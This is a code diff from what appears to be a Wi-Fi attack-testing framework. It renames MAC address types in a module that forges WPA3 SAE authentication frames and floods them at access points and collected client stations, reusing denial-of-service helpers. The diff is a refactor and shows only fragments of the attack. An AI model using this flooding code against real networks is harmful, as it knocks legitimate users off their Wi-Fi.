@@ -5,13 +5,14 @@
 #include <optional>
 #include <random>
 #include <string>
+#include <tins/tins.h>
 #include <unistd.h>
 #include <vector>
-#include <tins/tins.h>
 #include "attacks/DoS_hard/cookie_guzzler/cookie_guzzler.h"
 #include "attacks/DoS_hard/dos_helpers.h"
 #include "attacks/DoS_soft/bl0ck/bl0ck.h"
 #include "attacks/components/setup_connections.h"
+#include "attacks/mc_mitm/wifi_util.h"
 #include "config/RunStatus.h"
 #include "ex_program/hostapd/hostapd_helper.h"
 #include "interrupt.h"
@@ -90,8 +91,8 @@ struct Config {
 	int phase2_interval_ms = 50;
 };
 struct Context {
-	HWAddress<6> bssid;
-	vector<HWAddress<6>> stas;
+	MacAddr bssid;
+	vector<MacAddr> stas;
 	sae_helper::SAEPair sae;
 };
 mt19937 &rng() {
@@ -148,12 +149,12 @@ Channel make_channel(const int ch) {
 	const WifiBand band = ch <= dot11::CH_2_4_MAX ? WifiBand::BAND_2_4 : WifiBand::BAND_5;
 	return Channel{ static_cast<uint8_t>(ch), band, nullopt };
 }
-void add_unique(vector<HWAddress<6>> &v, const HWAddress<6> &mac) {
-	if(mac == HWAddress<6>()) return;
+void add_unique(vector<MacAddr> &v, const MacAddr &mac) {
+	if(mac == MacAddr()) return;
 	if(ranges::find(v, mac) == v.end()) v.push_back(mac);
 }
-vector<HWAddress<6>> collect_target_stas(RunStatus &rs, const Config &c) {
-	vector<HWAddress<6>> stas;
+vector<MacAddr> collect_target_stas(RunStatus &rs, const Config &c) {
+	vector<MacAddr> stas;
 	if(!c.target_sta_mac.empty()) {
 		stas.emplace_back(c.target_sta_mac);
 		return stas;
@@ -161,7 +162,7 @@ vector<HWAddress<6>> collect_target_stas(RunStatus &rs, const Config &c) {
 	// The configured client is always a valid victim.
 	if(const auto client = rs.actor("client")) {
 		try {
-			add_unique(stas, HWAddress<6>(client->get(SK::mac)));
+			add_unique(stas, MacAddr(client->get(SK::mac)));
 		} catch(const exception &e) {
 			log(LogLevel::DEBUG, "vendor_specific: client MAC not available: {}", e.what());
 		}
@@ -181,7 +182,7 @@ vector<HWAddress<6>> collect_target_stas(RunStatus &rs, const Config &c) {
 	return stas;
 }
 sae_helper::SAEPair resolve_sae(RunStatus &rs, const ActorPtr &attacker, const ActorPtr &ap,
-	const HWAddress<6> &ap_mac, const sae_defs::SaeGroup group, const bool capture) {
+	const MacAddr &ap_mac, const sae_defs::SaeGroup group, const bool capture) {
 	if(!capture) {
 		log(LogLevel::INFO, "vendor_specific: capture_sae=false, using generated SAE points (group {})", group);
 		return cookie_guzzler::make_probe_pair(static_cast<uint16_t>(group));
@@ -234,10 +235,10 @@ vector<uint8_t> confirm_body(const uint16_t send_confirm) {
 	for(size_t i = 0; i < token_len; ++i) body.push_back(rand_u8());
 	return body;
 }
-frame_raw_t make_auth(const HWAddress<6> &bssid, const HWAddress<6> &sta, const uint16_t algo,
+frame_raw_t make_auth(const MacAddr &bssid, const MacAddr &sta, const uint16_t algo,
 	const uint16_t seq, const uint16_t status, const vector<uint8_t> *body) {
-	Dot11Authentication auth(bssid, sta);
-	auth.addr3(bssid);
+	Dot11Authentication auth(tins_mac(bssid), tins_mac(sta));
+	auth.addr3(tins_mac(bssid));
 	auth.auth_algorithm(algo);
 	auth.auth_seq_number(seq);
 	auth.status_code(status);
@@ -470,8 +471,8 @@ long long send_case6(const int fd, const sockaddr_ll &addr, const ActorPtr &atta
 	const auto end   = start + seconds(c.attack_time_sec);
 	long long sent   = 0;
 	if(c.phase1_sec > 0) {
-		const HWAddress<6> bssid1 =
-			c.phase1_target_mac.empty() ? ctx.bssid : HWAddress<6>(c.phase1_target_mac);
+		const MacAddr bssid1 =
+			c.phase1_target_mac.empty() ? ctx.bssid : MacAddr(c.phase1_target_mac);
 		attacker->set_mon_channel(make_channel(c.phase1_channel > 0 ? c.phase1_channel : base_channel));
 		Context ctx1 = ctx;
 		ctx1.bssid    = bssid1;
@@ -509,8 +510,8 @@ void run_attack(RunStatus &rs) {
 	const Config cfg = read_config(rs);
 	const ActorPtr attacker = rs.get_actor("attacker");
 	const ActorPtr ap       = rs.get_actor("ap");
-	const HWAddress<6> ap_mac       = ap->get(SK::mac);
-	const HWAddress<6> target_bssid = cfg.target_mac.empty() ? ap_mac : HWAddress<6>(cfg.target_mac);
+	const MacAddr ap_mac       = ap->get(SK::mac);
+	const MacAddr target_bssid = cfg.target_mac.empty() ? ap_mac : MacAddr(cfg.target_mac);
 	const int send_channel          = cfg.attacker_channel > 0 ? cfg.attacker_channel : ap_channel(ap).ch_num;
 	Context ctx;
 	ctx.bssid = target_bssid;
